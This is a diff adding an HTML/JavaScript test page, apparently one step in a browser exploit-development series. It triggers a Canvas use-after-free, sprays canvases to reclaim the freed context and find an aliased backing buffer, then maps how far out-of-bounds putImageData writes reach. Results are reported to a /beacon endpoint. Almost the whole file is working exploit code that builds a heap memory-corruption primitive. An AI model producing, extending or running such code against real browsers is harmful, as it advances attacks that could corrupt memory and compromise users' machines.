@@ -1,0 +1,177 @@
+<!--
+  p820v1 — OOB row-offset BOUNDS mapping (how far can the cross-write reach?)
+  on the 14.23 Canvas UAF shared backing.
+
+  Base: p819 confirmed the OOB write (narrow ctx, 48x1) lands in the
+  shared backing's row1, readable from the TALLER alias (48x4).
+
+  p820 bounds tests:
+    B1. Vertical range: stale writes OOB rows y=1..N (stale is 48x1 so
+        EVERY y>=1 is OOB). Read from alias (48xH) rows 1..H-1: which
+        rows land? Determine the backing's actual allocated height vs
+        its declared height on each side.
+    B2. Horizontal range: stale writes OOB x=48..(48+K) at y=0 — read
+        back from alias rows 0..: does OOB x wrap into the NEXT row
+        (linear addressing) or is it clamped per row?
+    B3. Distance limit: stale writes at y=10000 (far OOB) — does the
+        call survive, process survive, bytes land? An upper bound on
+        the hit range (heap slab? whole heap?).
+    B4. Far-OOB fingerprint: write a unique 8B pattern at y=100..y=1000
+        via stale and grep reads via alias at those rows (declared only
+        up to H-1, so readback only valid for declared rows; for
+        beyond-H rows the read must come from ANOTHER alias canvas of
+        taller height... simplest: tall-alias canvas 48x1024 declared —
+        every row 1..1023 declared from alias's view → full cross-map).
+
+  Canvas dims chosen: stale = 48x1; alias = 48x1024 (48KB backing).
+  The OOB writes from stale reach up to 1023 rows cross-visible.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p820v1 - OOB bounds mapping (row range)</title></head>
+<body><pre id="out">p820v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P820-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p820v1 start');
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function hexFirst(id, count){
+  var s='';
+  var n = Math.min(count||4, id.data.length>>2);
+  for (var j=0;j<n*4;j++) s += ('0'+id.data[j].toString(16)).slice(-2);
+  return s;
+}
+
+function main(){
+  /* Note: the ALIAS canvas gets its dims changed AFTER the UAF pair is
+     established (per p819 S2 — dims change SURVIVED, backing shared). */
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  var aliasCanvas=sprayCtxs[aliasIdx].canvas;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* B0: resize alias to 48x1024 (48 px wide * 1024 rows) */
+  try{
+    aliasCanvas.height = 1024;
+    bk('B0','alias height set 1024');
+  }catch(e){bk('B0-ERR', e.message);}
+
+  /* B1: OOB paint y=1..16 via stale, with each row a UNIQUE COLOR.
+     If all land cross, the row-indexed write is unbounded within the
+     declared alias height. */
+  try{
+    var stamp=document.createElement('canvas'); stamp.width=4; stamp.height=1;
+    var sx=stamp.getContext('2d');
+    var written=0, failed=0;
+    for (var y=1; y<=16; y++){
+      try{
+        var r = (y*16)&0xFF, g = 0x10+y, b = 0x80+y;
+        sx.fillStyle='rgb('+r+','+g+','+b+')';
+        sx.fillRect(0,0,4,1);
+        var id = sx.getImageData(0,0,4,1);
+        staleCtx.putImageData(id, 0, y);   // OOB for stale (48x1), declared for alias
+        written++;
+      }catch(e){ failed++; }
+    }
+    bk('B1','wrote '+written+' OOB rows, failed '+failed);
+    // read back rows 1..16 from the alias and match each color
+    var matched=0, missIdx=[];
+    for (var y2=1; y2<=16; y2++){
+      var r2 = (y2*16)&0xFF, g2 = 0x10+y2, b2 = 0x80+y2;
+      var expect = ('0'+r2.toString(16)).slice(-2) + ('0'+g2.toString(16)).slice(-2) + ('0'+b2.toString(16)).slice(-2) + 'ff';
+      var got = '';
+      try{
+        var idr = alias.getImageData(0,y2,1,1);
+        got = hexFirst(idr, 1);
+      }catch(e){ got='ERR'; }
+      if (got.indexOf(expect) === 0) matched++; else missIdx.push(y2+':'+got);
+    }
+    bk('B1r','rows matched '+matched+'/16'+(missIdx.length? ' miss=['+missIdx.join(',')+']':''));
+  }catch(e){bk('B1-ERR', e.message);}
+
+  /* B2: horizontal OOB — the stale canvas is 48 wide; write a unique
+     color at x=48 (OOB x) and see whether it appears in the alias's
+     NEXT row start (linear addressing) or vanishes (per-row clamp). */
+  try{
+    var sx2 = null;
+    var stamp2=document.createElement('canvas'); stamp2.width=4; stamp2.height=1;
+    sx2 = stamp2.getContext('2d');
+    sx2.fillStyle='rgb(250,251,252)';
+    sx2.fillRect(0,0,4,1);
+    var id2 = sx2.getImageData(0,0,4,1);
+    try{ staleCtx.putImageData(id2, 48, 0); bk('B2','OOB x=48 write survived'); }
+    catch(e){ bk('B2-ERR','x=48 write threw: '+e.message); }
+    // where did it land? candidate 1: alias row1 start (linear x overflow)
+    var got10 = '';
+    try{ got10 = hexFirst(alias.getImageData(0,1,1,1), 1); }catch(e){}
+    bk('B2r','alias-row1-start='+got10+' (fafcfcff expected if linear)');
+  }catch(e){bk('B2-ERR', e.message);}
+
+  /* B3: distance limit — far OOB y=100 via stale */
+  try{
+    var stamp3=document.createElement('canvas'); stamp3.width=4; stamp3.height=1;
+    var sx3=stamp3.getContext('2d');
+    sx3.fillStyle='rgb(200,201,202)';
+    sx3.fillRect(0,0,4,1);
+    var id3 = sx3.getImageData(0,0,4,1);
+    try{ staleCtx.putImageData(id3, 0, 100); bk('B3','far-OOB y=100 write survived'); }
+    catch(e){ bk('B3-ERR','y=100 threw: '+e.message); }
+    var got100 = '';
+    try{ got100 = hexFirst(alias.getImageData(0,100,1,1), 1); }catch(e){ got100='ERR'; }
+    bk('B3r','alias-row100=' + got100 + ' (c8c9caff expected if reached)');
+  }catch(e){bk('B3-ERR', e.message);}
+
+  /* B4: extreme distance y=1000 — same test at 1KB range rows */
+  try{
+    var stamp4=document.createElement('canvas'); stamp4.width=4; stamp4.height=1;
+    var sx4=stamp4.getContext('2d');
+    sx4.fillStyle='rgb(99,98,97)';
+    sx4.fillRect(0,0,4,1);
+    var id4 = sx4.getImageData(0,0,4,1);
+    try{ staleCtx.putImageData(id4, 0, 1000); bk('B4','extreme OOB y=1000 write survived'); }
+    catch(e){ bk('B4-ERR','y=1000 threw: '+e.message); }
+    var got1000 = '';
+    try{ got1000 = hexFirst(alias.getImageData(0,1000,1,1), 1); }catch(e){ got1000='ERR'; }
+    bk('B4r','alias-row1000=' + got1000 + ' (636261ff expected if open-ended)');
+  }catch(e){bk('B4-ERR', e.message);}
+
+  bk('DONE','p820 v1 complete');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
